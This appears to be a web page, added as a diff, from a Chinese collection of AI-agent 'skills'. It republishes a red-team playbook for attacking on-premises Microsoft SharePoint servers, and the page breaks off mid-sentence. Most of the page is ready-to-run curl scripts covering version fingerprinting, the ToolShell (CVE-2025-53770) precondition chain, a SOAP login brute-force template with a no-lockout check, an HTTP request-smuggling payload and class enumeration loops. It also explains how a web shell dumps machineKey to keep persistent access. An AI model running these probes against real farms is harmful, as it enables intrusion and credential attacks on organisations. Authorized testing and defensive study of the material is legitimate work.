@@ -1,0 +1,228 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt Microsoft SharePoint Server (2013/2016/2019/Subscription Edition) on-prem farms — anonymous endpoint enumeration, version disclosure, legacy SOAP login bypass (Authentication.asmx), ToolShell precondition chain (CVE">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Step 1: anon GET ToolPane.aspx · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Step 1: anon GET ToolPane.aspx</h1>
+<p class="lede">Hunt Microsoft SharePoint Server (2013/2016/2019/Subscription Edition) on-prem farms — anonymous endpoint enumeration, version disclosure, legacy SOAP login bypass (Authentication.asmx), ToolShell precondition chain (CVE</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-sharepoint-55dd17f0bb/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-sharepoint-55dd17f0bb-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-sharepoint/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-sharepoint/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Target has SharePoint headers (SPRequestGuid, X-MS-InvokeApp, X-SharePointHealthScore, MicrosoftSharePointTeamServices) or paths (/<em>layouts/15/, /</em>vti<em>bin/, /</em>api/, /_catalogs/).</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>jq</code>, <code>openssl</code>, <code>python3</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash">   # Method 1: _vti_inf.html (always anonymous, always present)
+   curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.example/_vti_inf.html&quot;
+   # → FPVersion=&quot;16001000&quot; (15.x = SP2013, 16.x = SP2016/2019/SE)
+
+   # Method 2: _api/contextinfo POST (anonymous on most farms)
+   curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.example/_api/contextinfo&quot; \
+     -H &quot;Accept: application/json;odata=verbose&quot; \
+     | jq -r &#x27;.d.GetContextWebInformation.LibraryVersion&#x27;
+   # → &quot;15.0.5545.1000&quot; (full build number)
+
+   # Method 3: /_layouts/15/start.aspx body
+   curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.example/_layouts/15/start.aspx&quot; \
+     | grep -oE &quot;15\.[0-9]+\.[0-9]+\.[0-9]+|16\.[0-9]+\.[0-9]+\.[0-9]+&quot;
+</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>SharePoint Server (on-prem) is one of the richest enterprise attack surfaces in 2025-2026 bug bounty / red-team work. Three forces converge:</p><ol><li><strong>End-of-life unpatched code paths.</strong> SharePoint Server 2013 reached extended-support EoL on 2023-04-11 (final build <code>15.0.5545.1000</code> / KB5002381). Every SharePoint CVE published after that date is <strong>permanently unpatched</strong> on SP2013 farms. SP2016 reaches EoL 2026-07-14; SP2019 reaches EoL 2026-07-14 (next 2 months as of May 2026); only SP Subscription Edition is currently in active support.</li><li><strong>CVE-2025-53770 / 53771 &quot;ToolShell&quot;</strong> — July 2025 emergency-out-of-band patch chain for SPE / SP2019 / SP2016. The vulnerable code path (anonymous <code>/_layouts/15/ToolPane.aspx?DisplayMode=Edit</code> + anonymous <code>__REQUESTDIGEST</code> + unencrypted ViewState) is present in <strong>SP2013 too</strong> and will never receive a fix.</li><li><strong>Custom branded login pages forget legacy SOAP login.</strong> <code>/_vti_bin/Authentication.asmx</code> with the <code>Login</code> SOAP op is the SharePoint equivalent of WordPress XMLRPC bypass — accepts native Forms credentials anonymously with no rate limit on most farms even when the branded UI has lockout.</li></ol><p><strong>Highest-value SharePoint targets:</strong></p><ul><li><strong>SP2013 farms still on the public internet</strong> — every CVE since April 2023 is unpatched. Critical-severity findings.</li><li><strong>Dealer / partner / supplier portals</strong> built on SharePoint by enterprise integrators (German VW group, a enterprise system integrator, etc.) — high-impact business data, often nested inside corporate AD trees.</li><li><strong>SharePoint farms with anonymous Forms-auth zones</strong> — Authentication.asmx becomes anonymously brute-forceable.</li><li><strong>SharePoint inside corporate AD parent forests</strong> — NTLM Type-2 leak (see <code>hunt-ntlm-info</code>) discloses the parent forest membership.</li><li><strong>Telerik-integrated SharePoint installations</strong> — additional deserialization sinks on top of SP&#x27;s own.</li></ul><p><strong>Asset types that pay most:</strong> internet-reachable SP Server (any version) &gt; SP Online with custom solutions hooks &gt; intranet SP only after VPN compromise.</p><hr><h4>Attack Surface Signals</h4><p><strong>Response-header fingerprints (any one is sufficient — usually multiple co-occur):</strong></p><pre><code>SPRequestGuid: &lt;GUID&gt;                           (always — anonymous and authenticated)
+X-MS-InvokeApp: 1; RequireReadOnly              (SharePoint web request)
+X-SharePointHealthScore: 0                      (SharePoint specific)
+SPIisLatency: &lt;ms&gt;                              (SharePoint internal timing)
+SPRequestDuration: &lt;ms&gt;                         (SharePoint request duration)
+MicrosoftSharePointTeamServices: 16.0.10337.12109      (often stripped by ELB — but if present, exact version)
+X-Forms_Based_Auth_Required: &lt;login URL&gt;        (Forms-auth zone indicator)
+X-Forms_Based_Auth_Return_Url: &lt;return URL&gt;     (Forms-auth zone indicator)
+X-MSDAVEXT_Error: 917656; Access denied...      (WebDAV extension active)
+DAV: 1, 2                                       (WebDAV verbs supported)
+Set-Cookie: ASP.NET_SessionId=...               (always — IIS session)
+Set-Cookie: FedAuth=...; rtFa=...               (claims-mode auth)
+Set-Cookie: WSS_FullScreenMode=...              (SharePoint UI mode)</code></pre><p><strong>URL / path fingerprints:</strong></p><pre><code>/_layouts/15/                  (SP2013+ layouts root — SP2010 used /_layouts/ without the 15)
+/_layouts/14/                  (legacy SP2010 — almost EoL since 2020-10-13)
+/_layouts/16/                  (some SP2019 / SPE)
+/_vti_bin/                     (FrontPage-RPC + SOAP services)
+/_vti_pvt/                     (FrontPage-RPC config — usually 403)
+/_vti_inf.html                 (almost always anonymous; contains FPVersion banner)
+/_api/                         (modern REST API)
+/_api/$metadata                (OData metadata — often anonymous + large)
+/_api/contextinfo              (FormDigest issuer — POST only)
+/_catalogs/                    (site catalogs: masterpage, wp, lt, theme, solutions)
+/_catalogs/users/simple.aspx   (user list — usually 403)
+/_layouts/15/start.aspx        (anonymous landing — leaks version)
+/_layouts/15/ToolPane.aspx     (web part editor — ToolShell sink)
+/_layouts/15/Picker.aspx       (people/list picker — SafeControl recon)
+/_layouts/15/download.aspx     (SP-internal file resolver — NOT outbound SSRF)
+/_layouts/15/Authenticate.aspx (forms-auth redirector)
+/_layouts/15/SignOut.aspx      (logout)
+/_layouts/15/error.aspx        (error page — anonymous)
+/_layouts/15/AccessDenied.aspx (denied page — anonymous)
+/_layouts/15/scriptresx.ashx?culture=en-us&amp;name=core    (resource bundle leak)
+/_layouts/15/&lt;Customer&gt;/       (custom-branding modules — see Methodology step 8)
+/_vti_bin/Authentication.asmx  (THE legacy login bypass — see hunt-auth-bypass Legacy-Protocol Matrix)
+/_vti_bin/SharedAccess.asmx    (often anon-readable)
+/_vti_bin/lists.asmx           (auth-required on hardened farms)
+/_vti_bin/sites.asmx           (auth-required on hardened farms)
+/_vti_bin/sts/                 (Security Token Service — usually 302 to error)
+/sites/&lt;name&gt;/                 (site collections)
+/personal/&lt;user&gt;/              (MySite / OneDrive-for-Business)</code></pre><p><strong>Body signals (in HTML responses):</strong></p><pre><code>&lt;meta name=&quot;GENERATOR&quot; content=&quot;Microsoft SharePoint&quot; /&gt;
+RegisterSod(&quot;...&quot;,&quot;/_layouts/15/...&quot;);                    (Script-on-demand registration)
+var g_initUrl=&#x27;&#x27;;                                          (start.aspx MDS state)
+__REQUESTDIGEST                                            (CSRF token — leaks even to anon if endpoint mis-configured)
+__VIEWSTATEENCRYPTED=&quot;&quot;                                    (Sign-only ViewState — see hunt-aspnet)
+&quot;LibraryVersion&quot;:&quot;15.0.X.XXXX&quot;                             (in _api/contextinfo response)
+Version:15, webPermMasks:{High:0,Low:                      (in start.aspx body)
+HelpWindowKey(&#x27;WSSEndUser_troubleshooting                  (anonymous error.aspx body)</code></pre><p><strong>Tech-stack signals:</strong></p><ul><li><code>Server: Microsoft-IIS/10.0</code> + paths starting with <code>/_layouts/15/</code> → SharePoint 2013/2016/2019/SE</li><li>AWS ELB / ALB in front of SharePoint → cross-node ViewState MAC issues possible (see hunt-aspnet)</li><li><code>WWW-Authenticate: NTLM</code> on <code>/_api/web/CurrentUser</code> → dual-auth (Forms + NTLM); use <code>hunt-ntlm-info</code> for AD-topology disclosure</li><li><code>*.test.&lt;customer&gt;.tld</code> → test/staging mirror of production SharePoint; data often mirrored from prod</li></ul><hr><h4>Step-by-Step Hunting Methodology</h4><ol><li><strong>Fingerprint the SharePoint version.</strong> Build number leaks anonymously through several paths. Map the result to the CVE matrix immediately.</li></ol><pre><code class="language-bash">   # Method 1: _vti_inf.html (always anonymous, always present)
+   curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.example/_vti_inf.html&quot;
+   # → FPVersion=&quot;16001000&quot; (15.x = SP2013, 16.x = SP2016/2019/SE)
+
+   # Method 2: _api/contextinfo POST (anonymous on most farms)
+   curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.example/_api/contextinfo&quot; \
+     -H &quot;Accept: application/json;odata=verbose&quot; \
+     | jq -r &#x27;.d.GetContextWebInformation.LibraryVersion&#x27;
+   # → &quot;15.0.5545.1000&quot; (full build number)
+
+   # Method 3: /_layouts/15/start.aspx body
+   curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.example/_layouts/15/start.aspx&quot; \
+     | grep -oE &quot;15\.[0-9]+\.[0-9]+\.[0-9]+|16\.[0-9]+\.[0-9]+\.[0-9]+&quot;</code></pre><p><strong>Map to CVE matrix:</strong></p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Build</th><th scope="col" style="text-align:left">Edition</th><th scope="col" style="text-align:left">Status</th><th scope="col" style="text-align:left">Notable unpatched-after-EoL CVEs</th></tr></thead><tbody><tr><td style="text-align:left"><code>15.0.5545.1000</code></td><td style="text-align:left">SP2013 final CU</td><td style="text-align:left"><strong>EoL 2023-04-11</strong></td><td style="text-align:left">CVE-2023-29357, CVE-2023-33160/33157/36941, CVE-2024-21318/30043/38023/38024/38094, CVE-2025-53770/53771, CVE-2025-29794</td></tr><tr><td style="text-align:left"><code>16.0.10416.x</code></td><td style="text-align:left">SP2016</td><td style="text-align:left">EoL 2026-07-14</td><td style="text-align:left">depends on patch level</td></tr><tr><td style="text-align:left"><code>16.0.10417.x+</code></td><td style="text-align:left">SP2019 / SE</td><td style="text-align:left">active</td><td style="text-align:left">check Microsoft&#x27;s monthly Patch Tuesday</td></tr></tbody></table></div><ol><li><strong>Anonymous-endpoint matrix probe.</strong> Walk every endpoint in the table below in one pass. Anything anonymous becomes part of the attack chain.</li></ol><pre><code>   /_vti_inf.html                                          → version disclosure
+   /_layouts/15/start.aspx                                 → version disclosure + session minting
+   /_layouts/15/blank.htm                                  → benign anchor for smuggling probes
+   /_layouts/15/error.aspx                                 → request-validator behaviour probe
+   /_layouts/15/Authenticate.aspx?Source=                  → redirect-chain behaviour
+   /_layouts/15/AccessDenied.aspx?Source=                  → redirect-chain behaviour
+   /_layouts/15/SignOut.aspx                               → logout — anonymous OK
+   /_layouts/15/closeConnection.aspx                       → anonymous OK
+   /_layouts/15/scriptresx.ashx?culture=en-us&amp;name=SP.Res  → 35KB localised strings
+   /_layouts/15/scriptresx.ashx?culture=en-us&amp;name=core    → 277KB localised strings
+   /_layouts/15/ToolPane.aspx?DisplayMode=Edit             → ToolShell precondition (THIS IS THE BIG ONE)
+   /_layouts/15/Picker.aspx                                → SafeControl recon (see step 6)
+   /_layouts/15/&lt;CustomerName&gt;/pages/login/customlogin.aspx    → custom Forms login (replace `&lt;CustomerName&gt;` with target&#x27;s customer name)
+   /_vti_bin/Authentication.asmx                           → legacy SOAP login — anonymous brute-force (CRITICAL)
+   /_vti_bin/Authentication.asmx?WSDL                      → WSDL — confirms Login + Mode ops
+   /_vti_bin/SharedAccess.asmx                             → often anonymous
+   /_vti_bin/spsdisco.aspx                                 → SP service discovery
+   /_api/contextinfo (POST)                                → anonymous FormDigest mint (HIGH)
+   /_api/$metadata                                         → 381KB API surface enumeration
+   /_api/Search                                            → search service descriptor
+   /_api/web/CurrentUser                                   → 401 anon BUT WWW-Authenticate: NTLM leaks AD info (see hunt-ntlm-info)</code></pre><ol><li><strong>Legacy SOAP login bypass via Authentication.asmx.</strong> Cross-reference <code>hunt-auth-bypass</code> Legacy-Protocol Matrix. The standard probe:</li></ol><pre><code class="language-bash">   # First: confirm Mode = Forms (else this attack vector is N/A)
+   curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.example/_vti_bin/Authentication.asmx&quot; \
+     -H &quot;Content-Type: text/xml; charset=utf-8&quot; \
+     -H &quot;SOAPAction: http://schemas.microsoft.com/sharepoint/soap/Mode&quot; \
+     -d &#x27;&lt;?xml version=&quot;1.0&quot;?&gt;&lt;soap:Envelope xmlns:soap=&quot;http://schemas.xmlsoap.org/soap/envelope/&quot;&gt;&lt;soap:Body&gt;&lt;Mode xmlns=&quot;http://schemas.microsoft.com/sharepoint/soap/&quot; /&gt;&lt;/soap:Body&gt;&lt;/soap:Envelope&gt;&#x27;
+   # → &lt;ModeResult&gt;Forms&lt;/ModeResult&gt;  ← target is exploitable
+   # → &lt;ModeResult&gt;Windows&lt;/ModeResult&gt;  ← target uses Windows auth only; this vector N/A
+
+   # Then: confirm no rate limit / no lockout (synthetic non-existent users ONLY)
+   # Send 10 bursts at &quot;burst-test-synthetic-zzz&quot; with distinct wrong passwords
+   # If all 10 return 200 / 431 bytes / uniform timing → confirmed unlimited brute-force surface</code></pre><p><strong>Severity:</strong> Critical when anonymous + no rate limit + no lockout. Submit as bug-bounty even before demonstrating successful auth — the <em>unbounded credential validation</em> is the bug, not &quot;I cracked X credential.&quot;</p><ol><li><strong>ToolShell precondition chain probe</strong> (CVE-2025-53770 class). Three sub-requests:</li></ol><pre><code class="language-bash">   # Sub-step a: anonymous GET on ToolPane.aspx
+   curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.example/_layouts/15/ToolPane.aspx?DisplayMode=Edit&quot;
+   # Body should contain: __REQUESTDIGEST=&quot;0x...,...&quot;  AND  __VIEWSTATEENCRYPTED=&quot;&quot;
+   # If both: precondition stack is anonymous-reachable.
+
+   # Sub-step b: anonymous POST to /_api/contextinfo
+   curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.example/_api/contextinfo&quot; \
+     -H &quot;Accept: application/json;odata=verbose&quot; \
+     | jq -r &#x27;.d.GetContextWebInformation.FormDigestValue&#x27;
+   # Should return a valid digest with 1800s validity.
+
+   # Sub-step c: anonymous POST to ToolPane.aspx with that digest as X-RequestDigest
+   curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.example/_layouts/15/ToolPane.aspx?DisplayMode=Edit&quot; \
+     -H &quot;X-RequestDigest: &lt;digest from step b&gt;&quot; \
+     --data &quot;MSOSPWebPartManager_DisplayModeName=Browse&amp;MSOTlPn_Button=none&quot;
+   # Should return 200 OK — server treats anonymous-with-digest as authorised state-changing POST.</code></pre><p><strong>Severity:</strong> Critical on EoL SP2013 (no patch will ever ship). High on SP2016/2019/SE if <code>__VIEWSTATEENCRYPTED</code> is non-empty (encrypted ViewState mitigates the deserialization arm but precondition still warns of misconfig).</p><p><strong>IMPORTANT:</strong> Do NOT actually deliver a malicious ViewState payload. The precondition chain is sufficient evidence for the report. In the real CVE-2025-53770 chain, machineKey recovery is NOT a precondition for RCE: the auth-bypass (CVE-2025-49706, crafted Referer to ToolPane.aspx) + insecure deserialization (CVE-2025-49704) yield an initial web shell with no machineKey knowledge. The <code>&lt;machineKey&gt;</code> (ValidationKey/DecryptionKey) is then DUMPED by that web shell and used to forge signed <code>__VIEWSTATE</code> for persistent/unauthenticated re-exploitation. So machineKey is the loot of the first RCE and the persistence arm, not a gate in front of it — do not under-assess an exploitable farm just because machineKey is unknown.</p><ol><li><strong>NTLM Type-2 AD topology disclosure.</strong> Cross-reference <code>hunt-ntlm-info</code> for full methodology. Quick check:</li></ol><pre><code class="language-bash">   # Use Burp send_http1_request with keep-alive, or Python raw socket
+   # Anonymous Type-1 with NetBIOS-info request flag:
+   #   Authorization: NTLM TlRMTVNTUAABAAAAB4IIogAAAAAAAAAAAAAAAAAAAAAGAbEdAAAADw==
+   # Decode the Type-2 challenge → leaks NetBIOS domain, DNS forest, computer name</code></pre><p><strong>Severity:</strong> Medium when chained with internet exposure + default <code>WIN-XXXXXXXXXXX</code> hostname; Informational otherwise.</p><ol><li><strong>SafeControl enumeration via Picker.aspx.</strong> Picker.aspx differentiates two error states by class existence:<ul><li>Type EXISTS but not whitelisted: <code>&quot;Only PickerDialog types can be used with the dialog. The type should be configured as a safecontrol in this site.&quot;</code></li><li>Type DOES NOT exist: <code>&quot;Could not load type &#x27;&lt;Class&gt;&#x27; from assembly &#x27;Microsoft.SharePoint, Version=16.0.0.0, Culture=neutral, PublicKeyToken=71e9bce111e9429c&#x27;.&quot;</code></li></ul></li></ol><p>Feed a wordlist of <code>Microsoft.SharePoint.*.WebControls.*</code> and <code>Microsoft.SharePoint.WebPartPages.*</code> types to enumerate reachable classes. The list itself is recon for CVE-2019-0604-family chains.</p><pre><code class="language-bash">   for cls in \
+     &quot;Microsoft.SharePoint.WebControls.PeopleEditor&quot; \
+     &quot;Microsoft.SharePoint.WebControls.ItemPicker&quot; \
+     &quot;Microsoft.SharePoint.WebPartPages.DataFormWebPart&quot; \
+     ; do
+     curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.example/_layouts/15/Picker.aspx?PickerDialogType=$(python3 -c &#x27;import urllib.parse,sys;print(urllib.parse.quote(sys.argv[1]))&#x27; &quot;$cls&quot;)&amp;typeName=System.String&quot; \
+       | grep -oE &quot;&lt;title&gt;[^&lt;]+&lt;/title&gt;&quot;
+   done</code></pre><ol><li><strong><code>download.aspx</code> is NOT outbound SSRF — recognize and don&#x27;t waste time.</strong> SP&#x27;s <code>/_layouts/15/download.aspx?SourceUrl=</code> is an <strong>SP-internal path resolver</strong>, not a generic URL fetcher. Behaviours:<ul><li>External URL (<code>http://evil.example.com/x</code>) → 500 with <code>&quot;The Web application at &lt;URL&gt; could not be found&quot;</code> — server tried to resolve as an SP web app, didn&#x27;t fetch.</li><li>Same-origin file URL → 500 with <code>&quot;&lt;nativehr&gt;0x81070211&lt;/nativehr&gt;...Cannot open file &#x27;&lt;path&gt;&#x27;&quot;</code> — server tried SPFile.OpenBinary, file not found.</li><li>Files matching the extension blocklist (<code>.ashx</code>, <code>.asmx</code>, <code>.svc</code>, <code>.config</code>) → 500 with <code>&quot;file blocked from this Web site by the server administrators&quot;</code> regardless of whether the file exists.</li><li><code>file://</code>, UNC paths, <code>gopher://</code>, etc. → 500 with <code>&quot;Value does not fall within the expected range&quot;</code> — URL-scheme validator rejects.</li></ul></li></ol><p><strong>The error-message URL echo is NOT confirmation of SSRF.</strong> Confirm via Burp Collaborator OOB before claiming. (Cross-reference <code>hunt-ssrf</code> OOB-Or-It-Didn&#x27;t-Happen Gate.) Verified negative in authorized engagement: 38 Collaborator-tagged payloads across 12+ URL-accepting SP parameters → zero callbacks.</p><p>The extension blocklist also looks like a &quot;file-existence oracle&quot; (existing vs not-found returns different responses) but it&#x27;s actually just the SP file-extension policy. Don&#x27;t infer file presence from the blocklist response.</p><ol><li><strong>Custom-branding module enumeration.</strong> Customer-customised SP installations almost always have a <code>/_layouts/15/&lt;CustomerName&gt;/</code> directory tree. Find the name from the login URL (e.g. <code>/_layouts/15/&lt;CustomerName&gt;/pages/login/customlogin.aspx</code> → customer name is <code>&lt;CustomerName&gt;</code>). Then probe:</li></ol><pre><code class="language-bash">   for sub in pages Pages js Js JS css scripts handlers controls images config data services api; do
+     curl --max-time 30 --connect-timeout 10 -sk -o /dev/null -w &quot;%{http_code} %{size_download}\n&quot; \
+       &quot;https://target.example/_layouts/15/CustomerName/$sub/&quot;
+     # 301/302 with auth-redirect = directory exists; 404 = missing; 403 = directory listing blocked but path valid
+   done</code></pre><p>JS bundles often contain hardcoded endpoint URLs, hidden routes, internal API paths. Pull each with proper <code>Referer</code> header (some are referer-gated).</p><ol><li><strong>Search service probe.</strong> <code>/_api/Search</code> returns a small JSON descriptor anonymously. <code>/_api/search/query?querytext=&#x27;X&#x27;</code> returns 500 with stack trace if the Search Service Application is not running — useful infra disclosure but not directly exploitable.</li><li><strong>Authenticated post-login surfaces</strong> (if you have valid credentials):<ul><li><code>/_api/web/Lists</code> — enumerate lists</li><li><code>/_api/web/SiteUsers</code> — enumerate users</li><li><code>/_api/web/getfolderbyserverrelativeurl(&#x27;/Shared Documents&#x27;)/Files</code> — file enumeration</li><li><code>/_layouts/15/people.aspx</code> — user listing</li><li>Custom customer-branded modules — check for IDOR, business logic</li><li>Workflow Services (<code>/_api/SP.WorkflowServices.*</code>)</li></ul></li></ol><hr><h4>Payload &amp; Detection Patterns</h4><p><strong>Authentication.asmx Login (the canonical brute-force endpoint):</strong></p><pre><code class="language-xml">POST /_vti_bin/Authentication.asmx HTTP/1.1
+Host: target.example
+Content-Type: text/xml; charset=utf-8
+SOAPAction: http://schemas.microsoft.com/sharepoint/soap/Login
+Content-Length: 376
+
+&lt;?xml version=&quot;1.0&quot; encoding=&quot;utf-8&quot;?&gt;
+&lt;soap:Envelope xmlns:soap=&quot;http://schemas.xmlsoap.org/soap/envelope/&quot;&gt;
+  &lt;soap:Body&gt;
+    &lt;Login xmlns=&quot;http://schemas.microsoft.com/sharepoint/soap/&quot;&gt;
+      &lt;username&gt;USERNAME&lt;/username&gt;
+      &lt;password&gt;PASSWORD&lt;/password&gt;
+    &lt;/Login&gt;
+  &lt;/soap:Body&gt;
+&lt;/soap:Envelope&gt;</code></pre><p>Response codes:</p><ul><li><code>&lt;ErrorCode&gt;NoError&lt;/ErrorCode&gt;</code> → auth success; <code>&lt;CookieName&gt;FedAuth&lt;/CookieName&gt;</code> and <code>&lt;TimeoutSeconds&gt;...&lt;/TimeoutSeconds&gt;</code> follow</li><li><code>&lt;ErrorCode&gt;PasswordNotMatch&lt;/ErrorCode&gt;</code> → auth fail (uniform for non-existent users too — no enum leak via error string)</li><li>500 + <code>&lt;faultstring&gt;Value cannot be null. Parameter name: userName&lt;/faultstring&gt;</code> → empty username</li></ul><p><strong>ToolShell precondition reproduction:</strong></p><pre><code class="language-bash"># Step 1: anon GET ToolPane.aspx
+TP=$(curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.example/_layouts/15/ToolPane.aspx?DisplayMode=Edit&quot;)
+echo &quot;$TP&quot; | grep -oE &#x27;__VIEWSTATEENCRYPTED&quot; id=&quot;__VIEWSTATEENCRYPTED&quot; value=&quot;[^&quot;]*&quot;&#x27;
+# If value=&quot;&quot; → precondition
+
+# Step 2: anon FormDigest
+DIGEST=$(curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.example/_api/contextinfo&quot; \
+  -H &quot;Accept: application/json;odata=verbose&quot; \
+  | jq -r &#x27;.d.GetContextWebInformation.FormDigestValue&#x27;)
+echo &quot;Digest: ${DIGEST:0:40}...&quot;
+
+# Step 3: anon POST ToolPane with digest
+curl --max-time 30 --connect-timeout 10 -sk -X POST -H &quot;X-RequestDigest: $DIGEST&quot; \
+  --data &quot;MSOSPWebPartManager_DisplayModeName=Browse&amp;MSOTlPn_Button=none&quot; \
+  &quot;https://target.example/_layouts/15/ToolPane.aspx?DisplayMode=Edit&quot; \
+  -w &quot;\ncode=%{http_code} size=%{size_download}\n&quot;</code></pre><p><strong>HTTP TE.CL smuggling on AWS ELB + SP IIS back-end</strong> (consistent on SP farms behind AWS ELB):</p><pre><code>POST /_layouts/15/blank.htm HTTP/1.1
+Host: target.example
+Content-Length: 4
+Transfer-Encoding: chunked
+
+5c
+GPOST /404 HTTP/1.1
+Host: x
+Content-Length: 15
+
+x=1
+0
+</code></pre><p>Expected back-end hang: ~12 s vs ~0.16 s baseline (consistent across 5 trials). Obfuscation variants (<code>Transfer-Encoding : chunked</code>, <code>transfer-encoding: chunked</code>, trailing-space, mixed-case) produce a similar ~6 s hang.</p><p><strong>Picker.aspx SafeControl recon:</strong></p><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.example/_layouts/15/Picker.aspx?PickerDialogType=Microsoft.SharePoint.WebPartPages.DataFormWebPart&amp;typeName=System.String&quot; \
+  | grep -oE &quot;&lt;title&gt;[^&lt;]+&lt;/title&gt;&quot;
+# &quot;Only PickerDialog types...&quot; = exists, not whitelisted
+# &quot;Could not load type...&quot;    = does not exist</code></pre><hr><h4>Common Root Causes</h4><ol><li><strong><code>/_vti_bin/Authentication.asmx</code> left enabled on the public-zone IIS binding.</strong> SharePoint admins enable Forms auth on a custom login UI and don&#x27;t realise the legacy SOAP Login endpoint is independently reachable.</li><li><strong><code>viewStateEncryption=&quot;Auto&quot;</code> on layouts pages.</strong> SharePoint&#x27;s default ViewState mode signs-only for pages without sensitive form fields. Pages like ToolPane.aspx have <code>__VIEWSTATEENCRYPTED=&quot;&quot;</code> — exploitable if machineKey leaks.</li><li><strong><code>/_api/contextinfo</code> POST accessible anonymously.</strong> SharePoint Online and SPE 2024-07+ require auth on contextinfo. Earlier versions and most SP2013 farms allow anonymous POST → FormDigest token returned with 1800s validity. This is the second ToolShell precondition.</li><li><strong>NTLM enabled on public-zone IIS binding.</strong> Default dual-auth (Forms + NTLM) leaves NTLM Negotiate available to anonymous internet users. Type-2 challenge leaks AD topology.</li><li><strong>SP2013 farms past EoL still internet-exposed.</strong> Microsoft extended support ended 2023-04-11. Every post-April-2023 SharePoint CVE is unpatched. Common in enterprise integrator scenarios (system-integrator inside corporate-parent AD, SI-managed dealer portals).</li><li><strong><code>&lt;SafeControl&gt;</code> whitelist in web.config trusted as the only gate.</strong> Picker.aspx enforces an <code>instanceof PickerDialog</code> check, which is patched against the original CVE-2019-0604 vector — but the underlying SafeControl model itself is anonymously enumerable via the Picker.aspx error differential.</li><li><strong>AWS ELB + SP IIS without explicit Transfer-Encoding normalization.</strong> Default ELB forwards <code>Transfer-Encoding</code> to back-end IIS; IIS interprets <code>Content-Length</code> when both are present in a way that desyncs from ELB. Multiple TE-obfuscation variants bypass simple WAF rules.</li><li><strong>Default Windows-installer hostname (<code>WIN-XXXXXXXXXXX</code>) never renamed.</strong> Signal of rushed provisioning; correlates with default service-account passwords on SQL backend, default farm-account passwords on Central Admin, etc.</li><li><strong>Custom-branding module (<code>/_layouts/15/&lt;Customer&gt;/</code>) JS bundles loaded with <code>?v=YYYYMMDD</code> query strings.</strong> The query string reveals last-modified date — useful for &quot;this app is actively maintained&quot; vs &quot;this app is abandoned&quot; determination.</li><li><strong>Cross-node ViewState MAC failures when AWS ELB doesn&#x27;t pin session affinity to one WFE.</strong> Operationally broken (users hit 500s on every 